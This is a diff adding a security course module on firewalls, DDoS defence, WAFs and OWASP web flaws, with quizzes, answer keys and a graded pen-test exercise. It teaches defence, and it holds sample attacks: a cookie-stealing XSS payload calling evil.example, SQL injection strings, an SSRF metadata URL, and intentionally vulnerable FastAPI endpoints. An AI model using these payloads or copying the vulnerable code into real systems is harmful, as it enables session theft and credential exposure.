@@ -1,0 +1,466 @@
+slug: defense
+title: "Network & Web Application Defence"
+subtitle: Firewalls, segmentation, DMZs and cloud security groups; DDoS protection, IDS/IPS and WAFs; and the OWASP Top 10 web vulnerabilities — injection, XSS, broken access control, CSRF and SSRF — with the fixes developers apply
+icon: shield-check
+color: "#f97316"
+description: >
+  Most breaches come through two doors: a network that lets too much in, and application code that trusts user
+  input. Learn to design default-deny networks, absorb attacks with the right edge services, and recognise and fix
+  the web vulnerabilities behind headline breaches like MOVEit, Capital One and British Airways.
+outcomes:
+  - Design default-deny firewall rules, segmentation and cloud security groups
+  - Explain DDoS mitigation, IDS/IPS and WAFs and their limits
+  - Recognise and fix SQL injection and cross-site scripting
+  - Prevent broken access control (IDOR), CSRF and SSRF, and apply secure defaults
+
+sections:
+  - slug: firewalls
+    title: "Firewalls, Segmentation & Cloud Security Groups"
+    summary: Stateful firewalls and default deny, ingress vs egress rules, DMZ and network segmentation, micro-segmentation, and AWS/Azure/GCP security groups.
+    minutes: 15
+    content: |
+      # Firewalls & segmentation 🧱
+
+      ```definition
+      A **firewall** allows or blocks traffic by rules (source, destination, port, protocol). **Stateful** firewalls
+      remember connections, so replies to allowed outbound traffic come back automatically. Start from **default deny**
+      and allow only what's needed — **ingress** (incoming) *and* **egress** (outgoing). **Segmentation** splits the
+      network into zones (DMZ for public services, app tier, data tier) so a compromise in one zone can't reach everything.
+      ```
+
+      ```diagram
+      flowchart LR
+        I(("Internet")) -->|"443 only"| LB["Load balancer<br/>(public subnet / DMZ)"]
+        LB -->|"8000 from LB only"| APP["App servers<br/>(private subnet)"]
+        APP -->|"5432 from app SG only"| DB[("Database<br/>(private subnet)")]
+        ADM["Admins"] -->|"VPN / bastion"| APP
+      ```
+
+      | Security group | Inbound rule | Why |
+      |---|---|---|
+      | `lb-sg` | 443 from `0.0.0.0/0` (80 → redirect) | public website |
+      | `app-sg` | 8000 from **`lb-sg`** only | only the load balancer talks to apps |
+      | `db-sg` | 5432 from **`app-sg`** only | the database is never internet-facing |
+
+      ```example
+      **Open databases keep leaking.** Researchers routinely find tens of thousands of MongoDB, Elasticsearch and Redis
+      servers exposed to the internet with no authentication; automated "meow" attacks in 2020 wiped thousands of them.
+      The fix is boring and effective: databases in private subnets, security groups referencing other security groups
+      instead of `0.0.0.0/0`, and egress rules so a compromised server can't freely call out to attackers.
+      ```
+
+      ```check
+      Q: Which inbound rule is right for a production PostgreSQL security group?
+      - 5432 from 0.0.0.0/0
+      * 5432 from the application servers' security group only
+      - All ports from the VPC
+      - 22 and 5432 from anywhere
+      > Least access at the network layer.
+      ```
+
+    quiz:
+      - q: "Default deny means..."
+        options: ["Block everything forever", "Block all traffic unless a rule explicitly allows it", "Allow everything", "Deny only port 22"]
+        answer: 1
+        explain: "Allow-list."
+      - q: "A stateful firewall..."
+        options: ["Forgets connections", "Tracks connections so return traffic for allowed flows is permitted", "Only filters MACs", "Only works for UDP"]
+        answer: 1
+        explain: "Connection tracking."
+      - q: "Egress filtering controls..."
+        options: ["Incoming traffic", "Outgoing traffic", "DNS records", "Passwords"]
+        answer: 1
+        explain: "Stops data exfiltration and callbacks."
+      - q: "A DMZ is..."
+        options: ["A database", "A network zone for public-facing services, separated from internal networks", "A VPN", "A cipher"]
+        answer: 1
+        explain: "Buffer zone."
+      - q: "Referencing another security group as a source means..."
+        options: ["Any IP", "Only resources in that group may connect", "Public access", "Nothing"]
+        answer: 1
+        explain: "Identity-based rules."
+      - q: "Databases should usually live in..."
+        options: ["Public subnets", "Private subnets with no internet-facing access", "The DMZ", "CDNs"]
+        answer: 1
+        explain: "Data tier."
+      - q: "Segmentation limits..."
+        options: ["Bandwidth", "Lateral movement after a compromise", "DNS", "Encryption"]
+        answer: 1
+        explain: "Blast radius."
+      - q: "Exposed MongoDB/Elasticsearch servers are often caused by..."
+        options: ["Zero-days only", "Missing authentication plus open firewall rules", "TLS 1.3", "IPv6"]
+        answer: 1
+        explain: "Misconfiguration."
+      - q: "Micro-segmentation means..."
+        options: ["Smaller cables", "Fine-grained rules between individual workloads, not just zones", "One big network", "VLAN removal"]
+        answer: 1
+        explain: "Workload-level policy."
+      - q: "Port 80 open on a public website is acceptable when..."
+        options: ["Never", "It only redirects to HTTPS (with HSTS)", "It serves login pages", "It's for SSH"]
+        answer: 1
+        explain: "Redirect."
+
+  - slug: ddos-ids-waf
+    title: "DDoS, IDS/IPS & Web Application Firewalls"
+    summary: Volumetric vs protocol vs application-layer DDoS, CDNs and scrubbing, rate limiting, intrusion detection vs prevention, WAFs and their limits.
+    minutes: 15
+    content: |
+      # DDoS, IDS/IPS & WAFs 🌊
+
+      | Attack layer | Example | Mitigation |
+      |---|---|---|
+      | volumetric (L3/4) | UDP floods, reflection/amplification (DNS, memcached) | ISP/CDN scrubbing, anycast capacity |
+      | protocol | SYN floods | SYN cookies, edge protection |
+      | application (L7) | millions of HTTP requests to `/search` | rate limiting, caching, bot detection, WAF rules |
+
+      ```definition
+      An **IDS** (intrusion detection system) **alerts** on suspicious traffic or behaviour; an **IPS** sits inline and
+      **blocks** it. A **WAF** inspects HTTP requests and blocks common attack patterns (SQLi, XSS, bad bots) and can
+      rate-limit. WAFs buy time — they **don't replace fixing the vulnerable code**.
+      ```
+
+      ```example
+      **Record-breaking floods.** In 2018 **GitHub** absorbed a **1.35 Tbps** memcached amplification attack — attackers
+      sent tiny spoofed requests to exposed memcached servers, which replied with huge responses aimed at GitHub; its
+      DDoS provider mitigated it within minutes. In 2023 Google, Cloudflare and AWS disclosed the **HTTP/2 "Rapid
+      Reset"** technique, with Google reporting a peak of about **398 million requests per second**. Big sites survive
+      by putting a CDN/DDoS service with enormous capacity in front of their origin.
+      ```
+
+      ```recognize
+      Amplification works because the reflector's reply is much bigger than the request and the source IP is
+      spoofed. Never leave memcached, open DNS resolvers or NTP monlist exposed to the internet.
+      ```
+
+      ```check
+      Q: An IPS and an IDS both see an exploit attempt. What's the difference in what happens?
+      - Nothing
+      * The IDS raises an alert; the IPS (inline) blocks the traffic
+      - The IDS blocks; the IPS alerts
+      - Both reboot the server
+      > Detection vs prevention.
+      ```
+
+    quiz:
+      - q: "DDoS mainly threatens..."
+        options: ["Confidentiality", "Availability", "Integrity", "Authentication"]
+        answer: 1
+        explain: "Service down."
+      - q: "An amplification attack uses..."
+        options: ["Stolen passwords", "Spoofed requests to servers that send large replies to the victim", "SQL injection", "Phishing"]
+        answer: 1
+        explain: "Reflection."
+      - q: "GitHub's 2018 1.35 Tbps attack abused..."
+        options: ["DNS resolvers", "Exposed memcached servers", "BGP", "SSH"]
+        answer: 1
+        explain: "Memcached amplification."
+      - q: "An application-layer (L7) DDoS is best handled with..."
+        options: ["Bigger cables only", "Rate limiting, caching, bot detection and WAF rules", "Changing DNS TTL", "Disabling TLS"]
+        answer: 1
+        explain: "Smart filtering."
+      - q: "SYN cookies mitigate..."
+        options: ["XSS", "SYN flood attacks", "Phishing", "SQLi"]
+        answer: 1
+        explain: "Protocol attacks."
+      - q: "An IDS..."
+        options: ["Blocks traffic inline", "Detects and alerts on suspicious activity", "Encrypts traffic", "Assigns IPs"]
+        answer: 1
+        explain: "Detection."
+      - q: "A WAF primarily protects..."
+        options: ["Email", "Web applications at the HTTP layer", "Wi-Fi", "Disk encryption"]
+        answer: 1
+        explain: "Layer 7."
+      - q: "Why isn't a WAF enough on its own?"
+        options: ["It's slow", "Attackers find bypasses; the vulnerable code must still be fixed", "It blocks all traffic", "It only works on port 22"]
+        answer: 1
+        explain: "Defence in depth."
+      - q: "HTTP/2 Rapid Reset (2023) was..."
+        options: ["A TLS bug", "A technique for huge request-rate DDoS by rapidly opening and cancelling streams", "A phishing kit", "A BGP leak"]
+        answer: 1
+        explain: "Record L7 attacks."
+      - q: "Anycast helps DDoS defence by..."
+        options: ["Encrypting packets", "Spreading attack traffic across many data centres announcing the same IP", "Hiding DNS", "Blocking IPv6"]
+        answer: 1
+        explain: "Distributed capacity."
+
+  - slug: injection-xss
+    title: "Injection & Cross-Site Scripting (XSS)"
+    summary: SQL injection and parameterised queries, command injection, stored/reflected/DOM XSS, output encoding and templating, Content Security Policy — with real breaches.
+    minutes: 18
+    content: |
+      # Injection & XSS 💉
+
+      ```definition
+      **Injection** happens when user input is **mixed into code** — SQL, shell commands, LDAP — so the input changes the
+      code's meaning. Fix: **parameterised queries / prepared statements** (and ORMs), never string-building.
+      **Cross-site scripting (XSS)** happens when user input is placed into a web page without **encoding**, so it runs
+      as JavaScript in other users' browsers. Fix: auto-escaping templates/frameworks, context-aware encoding, and a
+      **Content Security Policy (CSP)** as a safety net.
+      ```
+
+      ```python-run
+      import html, sqlite3
+
+      db = sqlite3.connect(":memory:")
+      db.execute("CREATE TABLE users (name TEXT, is_admin INT)")
+      db.executemany("INSERT INTO users VALUES (?, ?)", [("alice", 0), ("bob", 0), ("admin", 1)])
+
+      attacker_input = "x' OR '1'='1"
+
+      # ❌ Vulnerable: input is concatenated into the SQL text
+      query = f"SELECT name FROM users WHERE name = '{attacker_input}'"
+      print("vulnerable query :", query)
+      print("rows returned    :", db.execute(query).fetchall())          # every user!
+
+      # ✅ Safe: the driver sends the value separately — it can never become SQL
+      print("parameterised    :", db.execute("SELECT name FROM users WHERE name = ?", (attacker_input,)).fetchall())
+
+      # XSS: encode on output
+      comment = '<script>fetch("https://evil.example/?c="+document.cookie)</script>'
+      print("\nunsafe HTML      :", f"<p>{comment}</p>"[:60], "…")
+      print("escaped HTML     :", f"<p>{html.escape(comment)}</p>"[:60], "…")
+      ```
+
+      ```example
+      **MOVEit (2023) and British Airways (2018).** The **Cl0p** gang exploited a **SQL injection** flaw in Progress
+      Software's MOVEit Transfer file-sharing product and stole data from thousands of organisations worldwide —
+      governments, banks, airlines, universities. At **British Airways**, attackers injected a few lines of malicious
+      JavaScript into the payment page (a "Magecart" web-skimming attack) and captured customers' card details as they
+      typed; the UK regulator fined BA £20 million. A strict CSP and integrity checks on scripts make that much harder.
+      ```
+
+      ```check
+      Q: Which code is safe from SQL injection?
+      - cursor.execute("SELECT * FROM users WHERE email = '" + email + "'")
+      - cursor.execute(f"SELECT * FROM users WHERE email = '{email}'")
+      * cursor.execute("SELECT * FROM users WHERE email = %s", (email,))
+      - cursor.execute("SELECT * FROM users WHERE email = '%s'" % email)
+      > Parameters, not string formatting.
+      ```
+
+    quiz:
+      - q: "SQL injection is possible when..."
+        options: ["Using an ORM correctly", "User input is concatenated into SQL text", "Using HTTPS", "Using prepared statements"]
+        answer: 1
+        explain: "Code/data mix."
+      - q: "The primary fix for SQL injection is..."
+        options: ["A WAF", "Parameterised queries / prepared statements", "Hiding error messages", "Base64-encoding input"]
+        answer: 1
+        explain: "Separate data from code."
+      - q: "Input `' OR '1'='1` against a vulnerable login query typically..."
+        options: ["Fails", "Makes the WHERE clause always true", "Encrypts the table", "Drops the network"]
+        answer: 1
+        explain: "Tautology."
+      - q: "XSS lets an attacker..."
+        options: ["Read the database directly", "Run JavaScript in other users' browsers on your site", "Change DNS", "Crack hashes"]
+        answer: 1
+        explain: "Client-side injection."
+      - q: "Stored XSS means..."
+        options: ["The payload is in the URL only", "The payload is saved (e.g. a comment) and served to every viewer", "It's in the cookie", "It's a CSS bug"]
+        answer: 1
+        explain: "Persistent."
+      - q: "The main XSS fix is..."
+        options: ["Hashing input", "Encoding output in context (auto-escaping templates)", "Longer passwords", "TLS"]
+        answer: 1
+        explain: "Escape on output."
+      - q: "Content Security Policy (CSP) helps by..."
+        options: ["Encrypting cookies", "Restricting which scripts may run on the page", "Blocking SQL", "Rate limiting"]
+        answer: 1
+        explain: "Safety net."
+      - q: "The 2023 MOVEit mass breach exploited..."
+        options: ["XSS", "SQL injection", "DDoS", "Phishing"]
+        answer: 1
+        explain: "Cl0p campaign."
+      - q: "A Magecart attack..."
+        options: ["Floods a site", "Injects JavaScript into checkout pages to skim card data", "Hijacks BGP", "Steals SSH keys"]
+        answer: 1
+        explain: "British Airways 2018."
+      - q: "Command injection is prevented by..."
+        options: ["Passing user input to a shell string", "Avoiding shells and passing arguments as a list with validation", "Using sudo", "Hiding the command"]
+        answer: 1
+        explain: "No shell interpolation."
+
+  - slug: access-csrf-ssrf
+    title: "Broken Access Control, CSRF, SSRF & Secure Defaults"
+    summary: IDOR and missing authorization checks (OWASP #1), CSRF and SameSite cookies, SSRF and cloud metadata, security headers, CORS, secrets and dependency hygiene.
+    minutes: 17
+    content: |
+      # Access control, CSRF, SSRF & secure defaults 🚪
+
+      | Vulnerability | What goes wrong | Fix |
+      |---|---|---|
+      | **Broken access control / IDOR** | `/invoices/1042` → change to `/invoices/1043` and see someone else's | check ownership/permissions on **every** request, server-side |
+      | **CSRF** | another site makes the victim's browser submit `POST /transfer` with their cookies | `SameSite` cookies, CSRF tokens, re-auth for sensitive actions |
+      | **SSRF** | the server fetches a user-supplied URL, e.g. `http://169.254.169.254/` (cloud metadata) | allow-list destinations, block internal ranges, IMDSv2, egress rules |
+      | **Security misconfiguration** | debug mode, default passwords, verbose errors, open storage buckets | hardened defaults, config review, scanning |
+      | **Vulnerable components** | old libraries with known CVEs | dependency scanning and patching (Log4Shell) |
+
+      ```python
+      # ❌ IDOR: any logged-in user can read any invoice by changing the id
+      @app.get("/invoices/{invoice_id}")
+      def get_invoice(invoice_id: int, user = Depends(current_user)):
+          return db.get(Invoice, invoice_id)
+
+      # ✅ Ownership enforced on the server
+      @app.get("/invoices/{invoice_id}")
+      def get_invoice(invoice_id: int, user = Depends(current_user)):
+          inv = db.get(Invoice, invoice_id)
+          if inv is None or inv.customer_id != user.customer_id:
+              raise HTTPException(404)       # don't reveal that it exists
+          return inv
+      ```
+
+      ```example
+      **Capital One (2019) and Optus (2022).** At Capital One, an attacker used a **server-side request forgery** through a
+      misconfigured web application firewall to query the AWS **instance metadata service**, obtained temporary cloud
+      credentials, and downloaded data on about **100 million** people from S3. AWS later made **IMDSv2** (session tokens
+      that block simple SSRF) the recommended default. Australian telco **Optus** reportedly exposed customer records
+      through an API endpoint that required **no authentication** and used guessable IDs — about 10 million people
+      affected. **Broken access control** is #1 in the OWASP Top 10 (2021).
+      ```
+
+      ```check
+      Q: A logged-in user changes /api/orders/5001 to /api/orders/5002 and sees a stranger's order. What's the vulnerability?
+      - XSS
+      * Broken access control (IDOR)
+      - CSRF
+      - SQL injection
+      > The server didn't check that the order belongs to the user.
+      ```
+
+    quiz:
+      - q: "IDOR stands for..."
+        options: ["Internet DNS Override Request", "Insecure Direct Object Reference", "Internal Data Over Router", "Injected DOM Output Rendering"]
+        answer: 1
+        explain: "Guessable IDs without checks."
+      - q: "OWASP Top 10 (2021) #1 is..."
+        options: ["Injection", "Broken access control", "XSS", "Cryptographic failures"]
+        answer: 1
+        explain: "Most common in tested apps."
+      - q: "Access control checks must happen..."
+        options: ["In the browser only", "On the server for every request", "Only at login", "In CSS"]
+        answer: 1
+        explain: "Never trust the client."
+      - q: "CSRF tricks..."
+        options: ["The server into fetching URLs", "A victim's browser into sending authenticated requests to your site", "DNS", "Databases"]
+        answer: 1
+        explain: "Cross-site request forgery."
+      - q: "A key CSRF defence is..."
+        options: ["Longer URLs", "SameSite cookies and CSRF tokens", "Hashing passwords", "IPv6"]
+        answer: 1
+        explain: "Origin binding."
+      - q: "SSRF lets an attacker..."
+        options: ["Run JavaScript in browsers", "Make your server send requests to internal or cloud metadata addresses", "Crack hashes", "Change DNS records"]
+        answer: 1
+        explain: "Server as a proxy."
+      - q: "169.254.169.254 is..."
+        options: ["A public DNS server", "The cloud instance metadata endpoint", "A router", "Localhost"]
+        answer: 1
+        explain: "Credentials live there."
+      - q: "The Capital One breach involved..."
+        options: ["XSS", "SSRF to the AWS metadata service via a misconfigured WAF", "Phishing", "A BGP hijack"]
+        answer: 1
+        explain: "~100M records."
+      - q: "IMDSv2 mitigates SSRF by..."
+        options: ["Encrypting S3", "Requiring a session token obtained with a PUT request", "Blocking DNS", "Removing IAM"]
+        answer: 1
+        explain: "Harder to abuse."
+      - q: "Returning 404 instead of 403 for another user's object..."
+        options: ["Is a bug", "Avoids confirming that the object exists", "Speeds up the API", "Breaks caching"]
+        answer: 1
+        explain: "Less information leakage."
+
+test:
+  title: "Module 5 test: Pen-Test Findings for the Shop"
+  summary: 15 questions on a cloud network config and four API endpoints — find the vulnerabilities and pick the right fixes.
+  pass_mark: 70
+  intro: |
+    A penetration test report for the shop includes its AWS security groups and four FastAPI endpoints.
+
+    | Security group | Inbound rules |
+    |---|---|
+    | `web-sg` (app servers) | TCP 443 from `0.0.0.0/0` · TCP 80 from `0.0.0.0/0` · **TCP 22 from `0.0.0.0/0`** |
+    | `db-sg` (PostgreSQL) | **TCP 5432 from `0.0.0.0/0`** |
+
+    ```python
+    @app.post("/login")
+    def login(username: str, password: str):
+        row = db.execute(
+            f"SELECT id FROM users WHERE username = '{username}' AND pw_hash = '{hash_pw(password)}'"
+        ).fetchone()
+        ...
+
+    @app.get("/invoices/{invoice_id}")
+    def invoice(invoice_id: int, user = Depends(current_user)):
+        return db.execute("SELECT * FROM invoices WHERE id = ?", (invoice_id,)).fetchone()
+
+    @app.get("/search")
+    def search(q: str):
+        return HTMLResponse(f"<h1>Results for {q}</h1>")
+
+    @app.post("/link-preview")
+    def link_preview(url: str):
+        return requests.get(url, timeout=5).text
+    ```
+    The session cookie is set as `Set-Cookie: session=…; Secure` (no `HttpOnly`, no `SameSite`).
+  questions:
+    - q: "What's the most urgent problem with `db-sg`?"
+      options: ["Nothing", "The database port is open to the whole internet — allow 5432 only from web-sg", "It should use UDP", "It needs port 80"]
+      answer: 1
+      explain: "Databases should never be internet-facing."
+    - q: "How should admin SSH (port 22) be handled?"
+      options: ["Keep 0.0.0.0/0", "Remove public 22; use a VPN/bastion with restricted sources, or a session manager", "Move it to port 80", "Allow only UDP 22"]
+      answer: 1
+      explain: "Exposed SSH is constantly brute-forced."
+    - q: "Port 80 open to the world on web-sg is acceptable if..."
+      options: ["It serves the login page", "It only redirects to HTTPS (plus HSTS)", "It's for the database", "Never acceptable"]
+      answer: 1
+      explain: "Redirect-only."
+    - q: "Which vulnerability does /login have?"
+      options: ["XSS", "SQL injection — input is placed into the SQL string", "SSRF", "CSRF"]
+      answer: 1
+      explain: "f-string SQL."
+    - q: "An attacker enters username `admin' --`. What likely happens?"
+      options: ["Login fails", "The rest of the query (password check) is commented out and they log in as admin", "The database is encrypted", "A 404"]
+      answer: 1
+      explain: "-- starts an SQL comment."
+    - q: "Correct fix for /login?"
+      options: ["Add a WAF only", "Use a parameterised query (placeholders) for username and hash", "Base64 the username", "Hide error messages"]
+      answer: 1
+      explain: "Parameters separate data from code."
+    - q: "What's wrong with /invoices/{invoice_id}?"
+      options: ["SQL injection", "Broken access control (IDOR) — any user can read any invoice by changing the id", "XSS", "Nothing — it uses parameters"]
+      answer: 1
+      explain: "No ownership check."
+    - q: "How do you fix /invoices?"
+      options: ["Use UUIDs only", "Check that the invoice belongs to the current user on the server (return 404 otherwise)", "Hide the id in the URL", "Add CAPTCHA"]
+      answer: 1
+      explain: "Random IDs help but aren't authorization."
+    - q: "What does /search?q=<script>…</script> lead to?"
+      options: ["SQL injection", "Reflected XSS — the script runs in the victim's browser", "SSRF", "DDoS"]
+      answer: 1
+      explain: "Unescaped output."
+    - q: "Why does the missing `HttpOnly` flag make the XSS worse?"
+      options: ["It doesn't", "Injected JavaScript can read document.cookie and steal the session", "It disables HTTPS", "It breaks SameSite"]
+      answer: 1
+      explain: "HttpOnly hides cookies from JS."
+    - q: "/link-preview with `url=http://169.254.169.254/latest/meta-data/iam/` is an example of..."
+      options: ["XSS", "Server-side request forgery (SSRF) against the cloud metadata service", "CSRF", "IDOR"]
+      answer: 1
+      explain: "As in the Capital One breach."
+    - q: "Best mitigations for /link-preview?"
+      options: ["Increase the timeout", "Allow-list destinations, block internal/link-local ranges, enforce IMDSv2 and egress rules", "Use POST instead of GET", "Cache responses"]
+      answer: 1
+      explain: "Layered SSRF defence."
+    - q: "Another site auto-submits a hidden form to POST /transfer while the user is logged in. Which cookie attribute helps most?"
+      options: ["Secure", "SameSite=Lax or Strict (plus a CSRF token)", "Max-Age", "Path=/"]
+      answer: 1
+      explain: "CSRF."
+    - q: "The team proposes adding a WAF instead of changing code. Best answer?"
+      options: ["Great, that fixes everything", "A WAF can reduce risk quickly, but the vulnerable code must still be fixed", "WAFs make things worse", "Only for DDoS"]
+      answer: 1
+      explain: "Defence in depth, not a substitute."
+    - q: "Which OWASP Top 10 (2021) category is #1 and matches the /invoices finding?"
+      options: ["Injection", "Broken Access Control", "Cryptographic Failures", "SSRF"]
+      answer: 1
+      explain: "Most common in tested applications."
